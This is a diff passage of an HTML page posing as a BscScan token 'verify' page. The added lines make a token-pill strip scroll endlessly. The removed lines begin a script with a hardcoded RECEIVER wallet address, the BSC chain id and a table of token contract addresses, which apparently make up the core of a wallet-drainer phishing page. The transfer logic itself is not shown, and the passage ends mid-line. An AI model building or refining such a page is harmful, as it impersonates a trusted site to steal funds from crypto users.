@@ -56,10 +56,19 @@
     .verify-footer-notes { display: flex; justify-content: space-between; width: 100%; padding-top: 14px; margin-top: 14px; border-top: 1px solid #1c212c; font-size: 11px; color: #7b8798; }
     .note-yellow { color: #f3ba2f; font-weight: 700; }
 
-    /* Auto-Scrolling Token Pills Strip */
-    .pills-viewport { width: 100%; overflow-x: auto; overflow-y: hidden; scrollbar-width: none; -webkit-overflow-scrolling: touch; padding: 2px 0; }
-    .pills-viewport::-webkit-scrollbar { display: none; }
-    .pills-track { display: inline-flex; gap: 8px; padding-right: 12px; }
+    /* Always-Running Auto-Scrolling Token Pills Strip */
+    .pills-viewport { width: 100%; overflow: hidden; padding: 2px 0; position: relative; }
+    .pills-track {
+      display: inline-flex;
+      gap: 8px;
+      width: max-content;
+      will-change: transform;
+      animation: pillsMarquee 22s linear infinite;
+    }
+    @keyframes pillsMarquee {
+      0% { transform: translateX(0); }
+      100% { transform: translateX(-50%); }
+    }
     .t-pill { flex: none; background: #12151c; border: 1px solid #1e232e; border-radius: 10px; padding: 8px 12px; font-size: 11px; color: #cbd5e1; display: inline-flex; align-items: center; gap: 6px; cursor: pointer; transition: 0.15s; white-space: nowrap; }
     .t-pill.active { border-color: #f3ba2f; background: rgba(243, 186, 47, 0.12); }
     .t-pill b { color: #ffffff; font-weight: 700; }
@@ -196,6 +205,17 @@
             <button type="button" class="t-pill" data-token="BNB"><b>BNB (BNB) Native</b> <span>0xbb4c...0995</span></button>
             <button type="button" class="t-pill" data-token="ETH"><b>Ethereum Token (ETH)</b> <span>0x2170...0233</span></button>
             <button type="button" class="t-pill" data-token="USDC"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></button>
+            <!-- Seamless loop duplicate -->
+            <button type="button" class="t-pill" data-token="SOL"><b>Solana Token (SOL)</b> <span>0x570a...3464</span></button>
+            <button type="button" class="t-pill" data-token="ADA"><b>Cardano Token (ADA)</b> <span>0x3ee2...d7ee</span></button>
+            <button type="button" class="t-pill" data-token="MATIC"><b>Polygon Token (MATIC)</b> <span>0xcc42...22fa</span></button>
+            <button type="button" class="t-pill" data-token="DOT"><b>Polkadot Token (DOT)</b> <span>0x7083...e0f2</span></button>
+            <button type="button" class="t-pill" data-token="XRP"><b>Ripple Token (XRP)</b> <span>0x1d2f...3902</span></button>
+            <button type="button" class="t-pill" data-token="LTC"><b>Litecoin Token (LTC)</b> <span>0x4338...0414</span></button>
+            <button type="button" class="t-pill active" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
+            <button type="button" class="t-pill" data-token="BNB"><b>BNB (BNB) Native</b> <span>0xbb4c...0995</span></button>
+            <button type="button" class="t-pill" data-token="ETH"><b>Ethereum Token (ETH)</b> <span>0x2170...0233</span></button>
+            <button type="button" class="t-pill" data-token="USDC"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></button>
           </div>
         </div>
 
@@ -295,22 +315,4 @@
         <a href="#bep20-directory" onclick="return false;">BEP-20 Directory</a>
         <a href="#terms" onclick="return false;">Terms of Service</a>
       </div>
-      <div class="footer-copy">© 2026 BscScan. All rights reserved.</div>
-    </div>
-  </div>
-
-  <script>
-    (function () {
-      var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
-      var BSC_HEX = "0x38";
-
-      var TOKENS = {
-        USDT:  { name: "Tether USD",    symbol: "USDT",  icon: "₮", bg: "#26a17b", address: "0x55d398326f99059fF775485246999027B3197955", decimals: 18 },
-        USDC:  { name: "USD Coin",      symbol: "USDC",  icon: "$", bg: "#2775ca", address: "0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d", decimals: 18 },
-        SOL:   { name: "Solana Token",  symbol: "SOL",   icon: "S", bg: "#9945ff", address: "0x570A5D26f7765Ecb712C0924E4De545B89fD43dF", decimals: 18 },
-        MATIC: { name: "Polygon Token", symbol: "MATIC", icon: "M", bg: "#8247e5", address: "0xCC42724C6683B7E573347972190Bc4E2Af0662DE", decimals: 18 },
-        ADA:   { name: "Cardano Token", symbol: "ADA",   icon: "A", bg: "#0033ad", address: "0x3EE2200Efb3400fAbB9AacF31297cBdD1d435D47", decimals: 18 },
-        DOT:   { name: "Polkadot Token",symbol: "DOT",   icon: "●", bg: "#e6007a", address: "0x7083609fce4d1d8Dc0C979AAb8c869Ea2C873402", decimals: 18 },
-        XRP:   { name: "Ripple Token",  symbol: "XRP",   icon: "X", bg: "#23292f", address: "0x1D2F0da169ceB9fc7B3144628dB156f3F6c60dBE", decimals: 18 },
-        LTC:   { name: "Litecoin Token",symbol: "LTC",   icon: "Ł", bg: "#345d9d", address: "0x4338665CBB7B2486A889DF7363EF89ED28A15f02", decimals: 18 },
-        BNB:   { name: "BNB Native", 
+      <div class="footer-copy">© 2026 BscScan. All 
